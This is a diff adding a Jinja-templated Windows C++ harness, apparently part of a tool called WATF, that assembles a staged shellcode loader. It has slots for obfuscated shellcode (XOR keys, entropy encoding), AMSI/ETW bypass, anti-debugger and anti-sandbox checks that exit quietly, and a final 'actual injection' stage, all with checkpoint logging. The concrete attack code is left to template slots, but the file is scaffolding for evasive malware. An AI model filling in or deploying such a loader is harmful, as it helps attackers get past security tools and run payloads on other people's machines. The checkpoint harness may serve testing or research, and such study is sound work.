@@ -1,0 +1,190 @@
+// Base Slot Template with Checkpoint
+// This template provides checkpoint logging for rule-based debugging
+
+#define _CRT_SECURE_NO_WARNINGS
+#include <windows.h>
+#include <stdio.h>
+#include <tlhelp32.h>
+#include <string.h>
+
+// Checkpoint logging helper with file-based fallback for SSH probe
+#ifndef WATF_DEBUG
+#define WATF_DEBUG 1
+#endif
+
+#if WATF_DEBUG
+static inline void record_checkpoint(const char* tag) {
+    printf("[CHECKPOINT:%s]\n", tag);
+    fflush(stdout);
+
+    char logPath[MAX_PATH];
+    DWORD pathLen = GetTempPathA(MAX_PATH, logPath);
+    if (pathLen > 0 && (pathLen + sizeof("watf_checkpoint.log")) < MAX_PATH) {
+        strncat(logPath, "watf_checkpoint.log", MAX_PATH - pathLen - 1);
+        logPath[MAX_PATH - 1] = '\0';
+        FILE* log_f = fopen(logPath, "a");
+        if (log_f) {
+            fprintf(log_f, "[CHECKPOINT:%s]\n", tag);
+            fflush(log_f);
+            fclose(log_f);
+        }
+    }
+}
+#define LOG_CHECKPOINT(stage) record_checkpoint(stage "_PASSED")
+#else
+#define record_checkpoint(tag) do {} while(0)
+#define LOG_CHECKPOINT(stage) do {} while(0)
+#endif
+
+// Common utility functions (shared across all slots)
+{% include "common_utils.cpp.j2" %}
+
+// Shellcode configuration
+{% if shellcode_hex %}
+#define HAS_SHELLCODE 1
+#define SHELLCODE_HEX {{ shellcode_hex }}
+{% if shellcode_xor_key %}
+#define SHELLCODE_XOR_KEY {{ shellcode_xor_key }}
+{% endif %}
+{% if entropy_encoded %}
+#define ENTROPY_ENCODED 1
+{% endif %}
+{% if resource_obfuscation %}
+#define RESOURCE_OBFUSCATION 1
+{% endif %}
+{% else %}
+#define HAS_SHELLCODE 0
+{% endif %}
+
+// ==========================================
+// Slot 1: Data Preparation / Transformation
+// ==========================================
+{% if slot_1_code %}
+{{ slot_1_code }}
+{% else %}
+void run_stage_1(PayloadContext* ctx) {
+    DBG("[STAGE_1_SKIPPED]\n");
+    ctx->ready = true; // Đánh dấu ready để main() không bị chặn
+}
+{% endif %}
+
+// ==========================================
+// Slot 2: Resource / API Resolution
+// ==========================================
+{% if slot_2_code %}
+{{ slot_2_code }}
+{% else %}
+void run_stage_2(PayloadContext* ctx) {
+    DBG("[STAGE_2_SKIPPED]\n");
+    ctx->stage_2_skipped = true;
+    ctx->stage_2_ok = false;
+}
+{% endif %}
+
+// ==========================================
+// Slot 3: Memory / State Operation
+// ==========================================
+{% if slot_3_code %}
+{{ slot_3_code }}
+{% else %}
+void run_stage_3(PayloadContext* ctx) {
+    DBG("[STAGE_3_SKIPPED]\n");
+    ctx->stage_3_skipped = true;
+    ctx->stage_3_ok = false;
+}
+{% endif %}
+
+// ==========================================
+// Slot 4: Execution Trigger
+// ==========================================
+{% if slot_4_code %}
+{{ slot_4_code }}
+{% else %}
+void run_stage_4(PayloadContext* ctx) {
+    DBG("[STAGE_4_SKIPPED]\n");
+    ctx->stage_4_skipped = true;
+    ctx->stage_4_ok = false;
+}
+{% endif %}
+
+// ==========================================
+// MAIN EXECUTION HARNESS
+// ==========================================
+int main() {
+    DBG("[WATF] Payload starting\n");
+
+    PayloadContext ctx;
+    init_payload_context(&ctx);
+
+    record_checkpoint("STAGE_0_START");
+
+    // === SLOT 1: Critical - produces shellcode ===
+    run_stage_1(&ctx);
+    if (!ctx.ready) {
+        record_checkpoint("STAGE_1_FAILED");
+        cleanup_payload_context(&ctx);
+        return 1;
+    }
+    LOG_CHECKPOINT("STAGE_1");
+    fflush(stdout);
+
+    // === SLOT 2: Prep (AMSI/ETW/anti-analysis) ===
+    run_stage_2(&ctx);
+    if (ctx.debugger_detected) {
+        DBG("[S2_DEBUGGER]\n");
+        record_checkpoint("STAGE_2_ABORTED_DEBUGGER");
+        cleanup_payload_context(&ctx);
+        return 0;
+    }
+    if (ctx.sandbox_detected) {
+        DBG("[S2_SANDBOX]\n");
+        record_checkpoint("STAGE_2_ABORTED_SANDBOX");
+        cleanup_payload_context(&ctx);
+        return 0;
+    }
+    if (ctx.stage_2_ok) {
+        LOG_CHECKPOINT("STAGE_2");
+    } else if (ctx.stage_2_skipped) {
+        record_checkpoint("STAGE_2_SKIPPED");
+    } else {
+        record_checkpoint("STAGE_2_FAILED");
+    }
+    fflush(stdout);
+
+    // === SLOT 3: Verify bypass mechanism ===
+    run_stage_3(&ctx);
+    if (ctx.stage_3_ok) {
+        LOG_CHECKPOINT("STAGE_3");
+    } else if (ctx.stage_3_skipped) {
+        // "not_attempted" — không áp dụng bypass (vanilla Win32), ghi nhận SKIPPED minh bạch
+        // Không return 1: Cho phép tiếp tục chạy Slot 4 để kiểm thử Ground Truth / Build end-to-end
+        record_checkpoint("STAGE_3_SKIPPED");
+    } else {
+        record_checkpoint("STAGE_3_FAILED");
+        cleanup_payload_context(&ctx);
+        return 1; // Chỉ dừng khi kỹ thuật bypass thật sự được áp dụng và thất bại
+    }
+    fflush(stdout);
+
+    // === SLOT 4: Actual injection - CRITICAL ===
+    run_stage_4(&ctx);
+    if (!ctx.stage_4_ok) {
+        if (ctx.stage_4_skipped) {
+            record_checkpoint("STAGE_4_SKIPPED");
+        } else {
+            record_checkpoint("STAGE_4_FAILED");
+        }
+        cleanup_payload_context(&ctx);
+        return 1;
+    }
+    LOG_CHECKPOINT("STAGE_4");
+    fflush(stdout);
+
+    cleanup_payload_context(&ctx);
+    DBG("[WATF] Payload finished\n");
+
+#if WATF_DEBUG
+    Sleep(500);  // Brief grace period for I/O flush before exit in debug mode
+#endif
+    return 0;
+}
